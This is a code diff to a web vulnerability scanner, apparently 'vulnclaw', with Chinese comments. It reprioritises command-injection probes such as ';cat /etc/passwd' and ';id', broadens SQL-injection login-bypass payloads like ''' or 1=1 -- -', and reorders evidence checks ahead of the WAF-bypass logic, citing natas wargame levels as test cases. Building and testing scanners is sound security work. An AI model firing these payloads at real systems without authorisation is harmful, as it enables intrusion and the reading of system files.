@@ -13,6 +13,7 @@
 import re
 import asyncio
 import time
+from urllib.parse import urljoin
 from vulnclaw.core.logger import logger
 from vulnclaw.core.settings import settings
 from vulnclaw.core.utils import (
@@ -113,6 +114,9 @@ _BOOL_PAIRS = (
 # Probe total limit: Quick failure optimization for 'whether to enter full scan', itself cannot become a full scan.
 _FAST_FAIL_MAX_PROBES = 6
 
+# R16q: 强特征回显探针标记 —— 命中即进快失败探针组(最多 2 条)。
+_CMDI_ECHO_MARKS = ('cat /etc/passwd', 'echo test', ';id', '|id')
+
 
 def select_fast_fail_probes(
     payloads: List[Tuple[str, str]],
@@ -127,6 +131,17 @@ def select_fast_fail_probes(
     """
     payloads = list(payloads or [])
     probes: List[Tuple[str, str]] = list(payloads[:2])
+
+    # R16q(2026-12-16): 强特征回显族优先 —— cat /etc/passwd / echo 类探针的响应差分或
+    # 强特征判据必命中，与时间盲注探针同权重放入快失败组；慢速大响应目标(2QPS+465KB)
+    # 预算稀缺，此族不进快失败组会整轮漏检（实证 natas-9，见 memory R16p）。
+    for _sp, _sd in payloads:
+        _s = str(_sp)
+        if _CMDI_ECHO_MARKS and any(_m in _s for _m in _CMDI_ECHO_MARKS):
+            if (_sp, _sd) not in probes:
+                probes.append((_sp, _sd))
+            if len([1 for _pp, _ in probes if any(_m in str(_pp) for _m in _CMDI_ECHO_MARKS)]) >= 2:
+                break
 
     pref = _DB_TIME_PREF.get(db_type) or _FALLBACK_TIME_PREF
     time_probes: List[Tuple[str, str]] = []
@@ -696,15 +711,28 @@ class SQLiEngine(BaseEngine):
             return False, 0.0
 
     # ---------- 族5: 登录表单 auth-bypass 业务判据探针 (natas14 假登录绕过) ----------
-    _AUTHBYPASS_FAIL_WORDS = ("incorrect", "wrong", "invalid", "failed", "error", "try again", "not found", "no such user")
+    # R16s(2026-12-16): 补 "denied"/"forbidden"/"login failed" —— natas14 拒绝文案是
+    # "Access denied!"，旧词表无 denied ⇒ base_fail=False 直接 return None，探针从未发出
+    # （实测基线含 Access denied!，注入 "' or 1=1 -- -" 后返回 Successful login!）。
+    _AUTHBYPASS_FAIL_WORDS = ("incorrect", "wrong", "invalid", "failed", "error", "try again",
+                              "not found", "no such user", "denied", "forbidden", "login failed")
     _AUTHBYPASS_SUCCESS_WORDS = ("successful", "welcome", "logged in", "logged_in", "access granted", "authenticated", "greeting", "release", "password is", "the password for natas")
     _AUTHBYPASS_PAYLOADS = ('" or 1=1 -- -', "' or 1=1 -- -", '" or "a"="a', "' or '1'='1")
 
     def _looks_like_login_form(self, text: str) -> bool:
+        """判定页面是否含登录表单（含口令输入位）。
+
+        R16s(2026-12-16): 旧实现只认 `type="password"`，但 natas14 的登录框是
+        `<input name="password">`（无 type 属性，浏览器默认 text 仍会被服务端当口令读）。
+        ⇒ 旧判据 looks=False ⇒ auth-bypass / truncation 探针从未发出。
+        现同时认 name/id 命中 password/passwd/pwd 的输入位。
+        """
         if not text or "<form" not in text.lower():
             return False
         low = text.lower()
-        return ('type="password"' in low or "type='password'" in low or "type=password" in low)
+        if ('type="password"' in low or "type='password'" in low or "type=password" in low):
+            return True
+        return re.search(r'<input[^>]*(name|id)\s*=\s*["\']?(pass|passwd|pwd|password)', low) is not None
 
     def _extract_form_fields(self, text: str) -> Tuple[str, Dict[str, str]]:
         """从登录表单提取 (form_action, 非 password 非 submit 字段 dict)。"""
@@ -1207,24 +1235,9 @@ class SQLiEngine(BaseEngine):
                         break
                     continue
 
-                waf_type = await self.detect_waf(attack_text)
-                if waf_type:
-                    self.log_debug(f"检测到 WAF ({waf_type})，尝试绕过...")
-                    bypass_result = await self.try_waf_bypass(
-                        url, param, payload, parsed_query, session,
-                        waf_type, normal_resp
-                    )
-                    if bypass_result:
-                        _confirmed = bypass_result
-                        break
-                    _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
-                    if _action == 'skip_family':
-                        self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
-                    if _action == 'abandon_param' and not _waf_tracker.protected_pending(_payload_families[_idx + 1:]):
-                        self.log_debug("WAF 按族持续阻断且绕过未成功，停止该参数后续检测")
-                        break
-                    continue
-
+                # R16r(2026-12-16): 与 CMDI 同源缺陷 —— 正文侧 WAF 签名是弱证据，
+                # 弱证据分支 continue 会吞掉已到手的强证据（SQL 报错特征）。此处把报错特征判据
+                # 前置于 WAF 启发式，保持两层防误报（基线已有 / payload 回显 均排除）。
                 matched_phrases = self._matched_sql_error_phrases(attack_text)
                 if matched_phrases:
                     # Baseline comparison (aligned with UNION path): If the error phrase already exists in the normal response
@@ -1257,6 +1270,24 @@ class SQLiEngine(BaseEngine):
                         f"参数 {param} 响应含 SQL 报错关键词但基线已存在，"
                         f"判定为静态噪声，跳过报错注入"
                     )
+                    continue
+
+                waf_type = await self.detect_waf(attack_text)
+                if waf_type:
+                    self.log_debug(f"检测到 WAF ({waf_type})，尝试绕过...")
+                    bypass_result = await self.try_waf_bypass(
+                        url, param, payload, parsed_query, session,
+                        waf_type, normal_resp
+                    )
+                    if bypass_result:
+                        _confirmed = bypass_result
+                        break
+                    _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
+                    if _action == 'skip_family':
+                        self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
+                    if _action == 'abandon_param' and not _waf_tracker.protected_pending(_payload_families[_idx + 1:]):
+                        self.log_debug("WAF 按族持续阻断且绕过未成功，停止该参数后续检测")
+                        break
                     continue
 
                 if is_time_based and elapsed >= 2.0:
@@ -1678,18 +1709,23 @@ class CMDIEngine(BaseEngine):
     ]
 
     payloads = [
+        # R16q(2026-12-16): 强特征回显族置顶 —— 90s 引擎窗口 @2QPS 只够发 ~19 请求，
+        # 强特征探针(cat /etc/passwd→root:x:0:0、id→uid=、echo→回显差分)判据必命中，
+        # 必须优先消耗预算；慢探针(ps/netstat/uname)排后。实证见 memory R16p。
         (";id", "分号注入-id"),
         ("|id", "管道注入-id"),
         ("`id`", "反引号注入-id"),
         ("$(id)", "命令替换-id"),
+        (";cat /etc/passwd", "cat passwd"),
+        ("|cat /etc/passwd", "cat passwd管道"),
+        (";echo test", "echo测试"),
+        ("|echo test", "echo管道"),
         (";whoami", "whoami"),
         ("|whoami", "whoami管道"),
         (";uname -a", "系统信息"),
         ("|uname -a", "系统信息管道"),
         (";pwd", "当前目录"),
         ("|pwd", "当前目录管道"),
-        (";echo test", "echo测试"),
-        ("|echo test", "echo管道"),
         (";ls -la", "ls命令"),
         ("|ls -la", "ls管道"),
         (";ps aux", "ps命令"),
@@ -1698,8 +1734,6 @@ class CMDIEngine(BaseEngine):
         ("|netstat -an", "netstat管道"),
         (";ifconfig", "ifconfig命令"),
         ("|ifconfig", "ifconfig管道"),
-        (";cat /etc/passwd", "cat passwd"),
-        ("|cat /etc/passwd", "cat passwd管道"),
         (";id;", "多分号"),
         ("|id|", "多管道"),
         (";id|", "混合分隔"),
@@ -2007,6 +2041,28 @@ class CMDIEngine(BaseEngine):
                         break
                     continue
 
+                # R16r(2026-12-16): 命令输出回显判据前置于 WAF 启发式。
+                # 实证(见 memory R16p/R16r): natas9 的 ;cat /etc/passwd 回显 465KB 字典正文，
+                # 其中含 "Azure"/"F5"/"CloudFront" 等英文词 ⇒ 正文侧 WAF 签名假阳性为 azure_waf，
+                # 走 try_waf_bypass 分支 continue 后丢掉已到手的 root:x:0:0 强证据 ⇒ 引擎 MISS。
+                # 处置: 先判命令输出（强证据，带基线对比+回显排除两层防误报），命中即收口；
+                # 未命中再走 WAF 启发式（弱证据）分支。
+                if self._has_cmd_output(attack_text, _normal_text or "", payload):
+                    evidence = self._extract_cmd_output(attack_text)
+                    _confirmed = {
+                        'url': url,
+                        'parameter': param,
+                        'payload': payload,
+                        'type': f'命令注入-CMD执行({desc})',
+                        'severity': 'High',
+                        'engine_confidence': '高',
+                        'confidence': 'high',
+                        'evidence': f"检测到命令输出: {evidence}",
+                        'elapsed': elapsed,
+                        'cmd_exec': True
+                    }
+                    break
+
                 waf_type = await self.detect_waf(attack_text)
                 if waf_type:
                     self.log_debug(f"检测到 WAF ({waf_type})，尝试绕过...")
@@ -2024,22 +2080,6 @@ class CMDIEngine(BaseEngine):
                         self.log_debug("WAF 按族持续阻断且绕过未成功，停止该参数后续检测")
                         break
                     continue
-
-                if self._has_cmd_output(attack_text, _normal_text or "", payload):
-                    evidence = self._extract_cmd_output(attack_text)
-                    _confirmed = {
-                        'url': url,
-                        'parameter': param,
-                        'payload': payload,
-                        'type': f'命令注入-CMD执行({desc})',
-                        'severity': 'High',
-                        'engine_confidence': '高',
-                        'confidence': 'high',
-                        'evidence': f"检测到命令输出: {evidence}",
-                        'elapsed': elapsed,
-                        'cmd_exec': True
-                    }
-                    break
 
                 if is_time_based and elapsed > 4.0:
                     verified, slow_times, fast = await self._verify_time_based_cmdi(
